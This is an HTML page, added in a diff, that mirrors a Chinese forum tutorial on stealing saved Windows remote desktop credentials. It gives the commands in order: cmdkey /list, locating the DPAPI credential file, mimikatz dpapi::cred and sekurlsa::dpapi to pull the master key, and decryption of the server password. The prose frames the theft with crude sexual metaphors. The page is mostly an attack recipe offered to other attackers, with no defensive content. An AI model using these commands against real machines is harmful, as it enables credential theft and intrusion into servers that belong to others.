@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>破解远程终端凭据，获取服务器密码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>破解远程终端凭据，获取服务器密码</h1>
+
+<div class="meta">
+
+作者：Anonymous
+
+<br>
+
+发布时间：2017-10-01 01:36:06
+
+<br>
+
+浏览：31554
+
+&nbsp;&nbsp;
+
+评论：73
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">破解远程终端凭据，获取服务器密码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-10-01 01:36:06</span>
+<span class="meta_comments"><a href="articles-41926.html#comments">73</a></span>
+                        <span class="meta_author"><a href="members-profile-888.html" title="Anonymous" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Anonymous</a></span>
+                        <span class="meta_eyes">31554</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="5"><strong><br>
+<br>
+测试环境：windows 10<br>
+<br>
+道友们应该碰到过管理在本地保存远程终端的凭据，凭据里躺着诱人的胴体(服务器密码)，早已让我们的大棒饥渴难耐了。<br>
+但是，胴体却裹了一身道袍(加密)，待老衲操起法器将其宽衣解带。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710010133df4eed0bc854ab65.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710010133df4eed0bc854ab65.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<font color="Red"><font size="3">0x01</font></font> 凭据管理器中查看Windows凭据：<font color="Red">TERMSRV/1xx.xxx.xxx.xx2</font><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710010133cc76caaa81644803.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710010133cc76caaa81644803.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+可通过命令行获取，执行: <font color="Red">cmdkey /list</font><br>
+注意:该命令务必在Session会话下执行，system下执行无结果。<br>
+<br>
+<br>
+<font color="Red"><font size="3">0x02</font></font> 凭据存储在用户目录下: <font color="Red">C:\Users\&lt;username&gt;\AppData\Local\Microsoft\Credentials\*</font>，<br>
+图中名为"FF359429D6F19C64BA7D3E282558EEB5"的文件即为目标凭据:<font color="Red">TERMSRV/1xx.xxx.xxx.xx2</font>的存储文件<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710010133de85b4d2e02de9b4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710010133de85b4d2e02de9b4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<font color="Red"><font size="3">0x03</font></font> 执行:<br>
+<div id="code0"><pre><code>mimikatz "dpapi::cred /in:C:\Users\xx\AppData\Local\Microsoft\Credentials\FF359429D6F19C64BA7D3E282558EEB5"</code></pre></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710010133f73326447a780849.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710010133f73326447a780849.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+pbData是凭据的加密数据，guidMasterKey是凭据的GUID: <font color="Blue">{d91b091a-ef25-4424-aa45-a2a56b47a699}</font>。<br>
+<br>
+<br>
+<font color="Red"><font size="3">0x04</font></font> 执行:<br>
+<div id="code1"><pre><code>mimikatz privilege::debug sekurlsa::dpapi</code></pre></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/17100101335e46e0e11d5639b9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/17100101335e46e0e11d5639b9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+根据目标凭据GUID: <font color="Blue">{d91b091a-ef25-4424-aa45-a2a56b47a699}</font>找到其关联的MasterKey，这个MasterKey就是加密凭据的密钥，即解密pbData所必须的东西。<br>
+<br>
+<br>
+<font color="Red"><font size="3">0x05</font></font> 拿到了MasterKey,服务器密码便唾手可得。执行解密命令:<br>
+<div id="code2"><pre><code>mimikatz "dpapi::cred /in:C:\Users\xx\AppData\Local\Microsoft\Credentials\FF359429D6F19C64BA7D3E282558EEB5 /masterkey:28d1f3252c019f9cxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx16dcec8e5dbf5cd0"</code></pre></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710010133a0bde34b6ad38f6f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710010133a0bde34b6ad38f6f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+解密出来的CredentialBlob即为凭据<font color="Red">TERMSRV/1xx.xxx.xxx.xx2</font>的服务器密码。<br>
+<br>
+<br>
+衣带渐宽终不悔，为伊消得人憔悴。阿弥陀佛。<br>
+<br>
+参考:<br>
+<font size="3">http://www.freebuf.com/articles/network/146460.html</font><br>
+<br>
+</strong></font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/08/88_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-888.html"><span>Anonymous</span></a><span class="posts">0篇文章</span><span class="posts">0篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">We are Anonymous!</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
